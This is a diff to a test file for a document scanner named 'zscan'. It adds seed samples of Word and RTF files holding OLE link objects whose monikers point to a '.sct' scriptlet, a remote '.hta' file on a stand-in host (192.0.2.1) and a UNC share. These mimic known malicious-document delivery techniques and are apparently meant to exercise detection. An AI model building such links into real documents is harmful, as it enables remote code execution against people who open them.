@@ -12,10 +12,12 @@ from zscan.cli import main
 from zscan.scanner import Scanner
 from zscan.yara_engine import YaraEngine
 
-from samples import (EICAR, PACKAGE_CLSID, benign_pe, build_cfb, build_elf, build_eml, build_jpeg, build_mbox, build_mp4,
-                     build_msg, build_png, build_ppt, build_tnef, equation_native, equation_object, mail_message,
-                     make_tar, make_zip, msg_tree, object_stream, ole1_object, ole10_native, package_object,
-                     packed_like_pe, pdf_attachment, pdf_document, pdf_stream, rtf_object)
+from samples import (EICAR, NEW_MONIKER, PACKAGE_CLSID, STDOLELINK_CLSID, benign_pe, build_cfb, build_elf, build_eml,
+                     build_jpeg, build_mbox, build_mp4, build_msg, build_png, build_ppt, build_tnef,
+                     composite_moniker, equation_native, equation_object, file_moniker, item_moniker, link_object,
+                     mail_message, make_tar, make_zip, moniker, msg_tree, object_stream, ole10_native, ole1_link,
+                     ole1_object, package_object, packed_like_pe, pdf_attachment, pdf_document, pdf_stream,
+                     rtf_object, url_moniker)
 
 # An equation: a LINE holding a matrix of one cell and an embellished character.
 MTEF = bytes.fromhex("0301010300" "0a01" "050000000101000000" "0102836100" "00" "22837800" "0602" "00" "00" "00")
@@ -56,6 +58,13 @@ SEEDS = {
     "rtf-objects": rtf_object(ole1_object("Package", ole10_native("a.js", b"var a;", sized=False)), "Package")
                    + rtf_object(ole1_object("Equation.3", equation_native(MTEF)))
                    + rtf_object(ole1_object("Equation.3", build_cfb(dict(equation_object(MTEF))))),
+    "doc-links": build_cfb({"WordDocument": bytes(512), "ObjectPool": {
+        "_1": link_object(composite_moniker(file_moniker("C:\\t\\a.sct"), moniker(NEW_MONIKER, bytes(16))),
+                          relative=url_moniker("http://192.0.2.1/a.hta")),
+        "_2": link_object(composite_moniker(file_moniker("C:\\b.xlsx"), item_moniker("Sheet1!R1C1")))}}),
+    "rtf-links": rtf_object(ole1_object("OLE2Link", build_cfb(dict(link_object(url_moniker("http://192.0.2.1/a.hta"))),
+                                                              root_clsid=STDOLELINK_CLSID)), "Word.Document.8")
+                 + rtf_object(ole1_link("Excel.Sheet.8", "\\\\192.0.2.1\\s\\b.xls", "Sheet1")),
 }
 
 
